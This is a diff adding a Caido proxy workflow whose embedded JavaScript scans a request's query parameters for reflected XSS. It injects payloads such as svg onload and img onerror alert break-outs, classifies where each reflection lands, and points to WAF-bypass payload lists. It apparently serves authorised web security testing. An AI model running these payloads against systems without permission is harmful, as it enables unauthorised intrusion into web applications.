@@ -1,0 +1,91 @@
+{
+  "description": "For the selected request, injects a set of XSS canary payloads into each query parameter (one at a time), re-sends, and checks whether the payload is reflected UN-encoded in the response. It reports the reflection CONTEXT (HTML body / attribute / script / comment) so you know which break-out",
+  "edition": 2,
+  "graph": {
+    "edges": [
+      {
+        "source": {
+          "exec_alias": "exec",
+          "node_id": 0
+        },
+        "target": {
+          "exec_alias": "exec",
+          "node_id": 2
+        }
+      },
+      {
+        "source": {
+          "exec_alias": "exec",
+          "node_id": 2
+        },
+        "target": {
+          "exec_alias": "exec",
+          "node_id": 1
+        }
+      }
+    ],
+    "nodes": [
+      {
+        "alias": "active_start",
+        "definition_id": "caido/active-start",
+        "display": {
+          "x": 80,
+          "y": 40
+        },
+        "id": 0,
+        "inputs": [],
+        "name": "Active Start",
+        "version": "0.1.0"
+      },
+      {
+        "alias": "active_end",
+        "definition_id": "caido/active-end",
+        "display": {
+          "x": 80,
+          "y": 340
+        },
+        "id": 1,
+        "inputs": [],
+        "name": "Active End",
+        "version": "0.1.0"
+      },
+      {
+        "alias": "javascript",
+        "definition_id": "caido/http-code-js",
+        "display": {
+          "x": 80,
+          "y": 180
+        },
+        "id": 2,
+        "inputs": [
+          {
+            "alias": "request",
+            "value": {
+              "data": "$active_start.request",
+              "kind": "ref"
+            }
+          },
+          {
+            "alias": "response",
+            "value": {
+              "data": "$active_start.response",
+              "kind": "ref"
+            }
+          },
+          {
+            "alias": "code",
+            "value": {
+              "data": "/**\n * ============================================================================\n *  ACTIVE WORKFLOW \u2014 XSS Prober (reflected, context-aware)\n * ============================================================================\n *  WHAT IT DOES\n *    For the selected request, injects a set of XSS canary payloads into each\n *    query parameter (one at a time), re-sends, and checks whether the payload\n *    is reflected UN-encoded in the response. It reports the reflection CONTEXT\n *    (HTML body / attribute / script / comment) so you know which break-out\n *    payload to use next.\n *\n *    It proves *reflection* automatically; you then confirm execution in a real\n *    browser (reflection + right context = XSS). This is the core of \"prove it\n *    in every variant\": run it, then escalate with payloads/xss/.\n *\n *  HOW TO RUN\n *    Right-click a request in HTTP History / Replay -> Run workflow -> XSS Prober.\n *    Build: Active Start -> Javascript(this) -> Active End.\n *\n *  \u26a0 Only against authorised targets. Uses benign, non-persistent canaries.\n *\n *  @param {HttpInput} input   - { request, response }\n *  @param {SDK} sdk\n * ============================================================================\n */\nexport async function run({ request }, sdk) {\n  if (!request) { sdk.console.log(\"XSS Prober: no request.\"); return; }\n\n  // Unique canary so we can find our exact reflection and judge encoding.\n  const rid = Math.random().toString(36).slice(2, 8);\n  const marker = `cxss${rid}`;\n\n  // Payloads carrying metacharacters that matter in different contexts.\n  const payloads = [\n    `${marker}<x>`,                              // raw < > survive? -> HTML injection\n    `${marker}\"'`,                               // quotes survive?  -> attribute break-out\n    `\"><svg onload=alert(${rid})>${marker}`,     // tag break-out\n    `'><img src=x onerror=alert(${rid})>${marker}`,\n    `javascript:alert(${rid})//${marker}`,       // href/src sinks\n    `${marker}*/</script><script>alert(${rid})</script>`, // script-context break-out\n  ];\n\n  const bodyToString = (body) => {\n    if (!body) return \"\";\n    try { if (typeof body.toText === \"function\") return body.toText(); } catch (e) {}\n    try { if (typeof body.toRaw === \"function\") return sdk.asString(body.toRaw()); } catch (e) {}\n    try { return sdk.asString(body); } catch (e) {}\n    return String(body);\n  };\n\n  // Inject `payload` into a single query parameter and send.\n  const sendWithParam = async (paramName, payload) => {\n    const spec = request.toSpec();\n    const query = request.getQuery() || \"\";\n    const parts = query.split(\"&\").filter(Boolean);\n    let replaced = false;\n    const rebuilt = parts.map((p) => {\n      const eq = p.indexOf(\"=\");\n      const name = eq === -1 ? p : p.slice(0, eq);\n      if (name === paramName) { replaced = true; return name + \"=\" + encodeURIComponent(payload); }\n      return p;\n    });\n    if (!replaced) rebuilt.push(paramName + \"=\" + encodeURIComponent(payload));\n    const newQuery = rebuilt.join(\"&\");\n    try { spec.setQuery(newQuery); }\n    catch (e) { try { spec.setPath(request.getPath() + \"?\" + newQuery); } catch (e2) {} }\n    return sdk.requests.send(spec);\n  };\n\n  // Classify where the marker landed in the body.\n  const classifyContext = (body) => {\n    const i = body.indexOf(marker);\n    if (i === -1) return null;\n    const around = body.slice(Math.max(0, i - 80), i + 80);\n    if (/<script[^>]*>[^<]*$/i.test(body.slice(0, i))) return \"JavaScript / <script> context\";\n    if (/=[\"'][^\"']*$/.test(body.slice(0, i))) return \"HTML attribute value\";\n    if (/<!--[^>]*$/.test(body.slice(0, i))) return \"HTML comment\";\n    return \"HTML body / text\";\n  };\n\n  const query = request.getQuery() || \"\";\n  const paramNames = query.split(\"&\").filter(Boolean).map((p) => (p.indexOf(\"=\") === -1 ? p : p.slice(0, p.indexOf(\"=\"))));\n  if (!paramNames.length) {\n    sdk.console.log(\"XSS Prober: no query parameters to test. (Add params, or adapt for body/path.)\");\n    return;\n  }\n\n  let proven = false;\n  for (const name of paramNames) {\n    for (const payload of payloads) {\n      let res;\n      try { res = await sendWithParam(name, payload); } catch (e) { continue; }\n      const body = bodyToString(res.response.getBody());\n      if (!body) continue;\n\n      // Did our RAW payload (with metacharacters) survive un-encoded?\n      const rawReflected = body.indexOf(payload) !== -1;\n      const markerReflected = body.indexOf(marker) !== -1;\n\n      if (rawReflected) {\n        proven = true;\n        const ctx = classifyContext(body) || \"unknown\";\n        sdk.console.log(`[XSS] param \"${name}\" reflects RAW payload (${ctx}): ${payload}`);\n        await sdk.findings.create({\n          title: `Reflected XSS likely \u2014 param \"${name}\"`,\n          description:\n            `Parameter \"${name}\" on ${request.getMethod()} ${request.getPath()} (${request.getHost()}) ` +\n            `reflected the payload WITHOUT encoding:\\n  ${payload}\\nContext: ${ctx}\\n\\n` +\n            `This is a strong reflected-XSS signal. Confirm execution in a browser and prove every ` +\n            `context (payloads/xss/). Fix: context-aware output encoding + CSP.`,\n          reporter: \"Active: XSS Prober\",\n          request: res.request,\n        });\n        break; // next parameter\n      } else if (markerReflected) {\n        sdk.console.log(`[XSS] param \"${name}\" reflects marker but metacharacters appear encoded \u2014 try filter-bypass payloads/xss/waf-bypass.txt`);\n      }\n    }\n  }\n\n  if (!proven) sdk.console.log(\"XSS Prober: no un-encoded reflection found. Try stored/DOM sinks and payloads/xss/.\");\n}\n",
+              "kind": "string"
+            }
+          }
+        ],
+        "name": "Javascript",
+        "version": "0.1.0"
+      }
+    ]
+  },
+  "id": "4df26b91-adf4-4595-9298-eae63b2a55db",
+  "kind": "active",
+  "name": "XSS Prober (reflected, context-aware)"
+}
